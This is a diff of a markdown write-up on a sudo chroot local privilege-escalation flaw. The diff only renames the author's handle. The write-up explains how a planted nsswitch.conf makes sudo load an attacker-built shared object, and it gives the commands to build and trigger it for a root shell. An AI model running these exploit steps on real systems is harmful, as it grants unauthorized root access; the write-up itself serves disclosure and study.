@@ -46,16 +46,16 @@ To function properly within a chroot jail, the target directory must contain **a
 Below is an example  Sudo rule. The lowpriv account is allowed to execute `/bin/bash` under `/web`. In this example rule, the user does not pass the chroot directory using the command-line options. Instead, Sudo will `chroot` to `/web` prior to executing `/bin/bash`. Meaning `/web` becomes bash's root directory.
 
 ```shell
-vipa0z $ sudo chroot=/web /bin/bash
+magev0 $ sudo chroot=/web /bin/bash
 after ch:
 /web/bin/bash
 ```
 
 When the command is executed via Sudo, the root path will be set to `/web`, so` /web/bin/bash` must exist along with any linked libraries. The example below of `lsof` command output shows the lowpriv user running `/bin/bash` under `/web` via `rtd`: (short for root dir).
 ```shell
-vipa0z $ sudo chroot /web /bin/bash
+magev0 $ sudo chroot /web /bin/bash
 
-vipa0z $ lsof 
+magev0 $ lsof 
 COMMAND    PID USER   FD   TYPE DEVICE SIZE/OFF    NODE NAME 
 bash    160095 root  cwd    DIR  252,0     4096 1048596 /web 
 bash    160095 root  rtd    DIR  252,0     4096 1048596 /web 
@@ -129,17 +129,17 @@ the above _ldap_ source translates to `libnss_ldap.so`. When an NSS function use
 
 Because of this behavior,  **any local user can trick Sudo into loading  an arbitrary shared object**, via our own `nsswitch` that we put inside the chroot directory as `/web/etc/nsswitch.conf`,  resulting in arbitrary code execution as root. 
 
-To exploit this issue, the following _/etc/nsswitch.conf_ file was placed inside of the chrooted environment. The _/vipa0z_ NSS "source" is translated to _libnss_/vipa0z.so.2, which is a shared object under a path we control.
+To exploit this issue, the following _/etc/nsswitch.conf_ file was placed inside of the chrooted environment. The _/magev0_ NSS "source" is translated to _libnss_/magev0.so.2, which is a shared object under a path we control.
 
 ```shell
-passwd: /vipa0z
+passwd: /magev0
 ```
 The folllowing stack trace shows the malicious shared object that has been loaded by Sudo. 
 
 ```cpp
-#0  0x0000763a155db181 in woot () from libnss_/vipa0z.so.2
+#0  0x0000763a155db181 in woot () from libnss_/magev0.so.2
 #1  0x0000763a1612271f in call_init
-#8  0x0000763a1612a164 in _dl_open (file="libnss_/vipa0z.so.2", 
+#8  0x0000763a1612a164 in _dl_open (file="libnss_/magev0.so.2", 
 #14 0x0000763a15f53a0f in module_load
 #15 0x0000763a15f53ee5 in __nss_module_load
 #17 0x0000763a15f5460b in __GI___nss_lookup_function
@@ -172,7 +172,7 @@ Next, the code calls `chroot("/")`, effectively **breaking out of the chroot jai
 we then **Create a fake `nsswitch.conf`** inside the `woot` directory and inject the following line:
 ```shell
 mkdir -p woot/etc libnss_
-echo "passwd: /vipa0z" > woot/etc/nsswitch.conf
+echo "passwd: /magev0" > woot/etc/nsswitch.conf
 cp /etc/group woot/etc
 gcc -shared -fPIC -Wl,-init,woot -o libnss_/woot1337.so.2 woot1337.c
 
@@ -180,16 +180,16 @@ echo "woot!"
 sudo -R woot woot
 rm -rf ${STAGE?}
 ```
-This instructs the system to treat `/vipa0z` as the NSS source when resolving user account information (like `/etc/passwd`). When the system sees this entry, it will attempt to load a shared object named `libnss_vipa0z.so`.
+This instructs the system to treat `/magev0` as the NSS source when resolving user account information (like `/etc/passwd`). When the system sees this entry, it will attempt to load a shared object named `libnss_magev0.so`.
 ```
 cp /etc/group /web/etc
 ```
 
 **Copy `/etc/group`** into the jail so group lookups don’t fail when the process runs in chroot.
     
-- **Compile the shared object** (`vipa0z.c`) into a `.so` file and move it to a `/libnss_` directory (the _lib_ folder)
+- **Compile the shared object** (`magev0.c`) into a `.so` file and move it to a `/libnss_` directory (the _lib_ folder)
 ```
-gcc -shared -fPIC -Wl,-init,web -o libnss_/vipa0z.so.2 vipa0z.c
+gcc -shared -fPIC -Wl,-init,web -o libnss_/magev0.so.2 magev0.c
 ```
 
 Executing on Ubuntu 24.04.2 LTS server with `Sudo v1.9.15p5`, using an unprivileged user with no Sudo rules defined, results in a root shell outside of the chrooted environment.
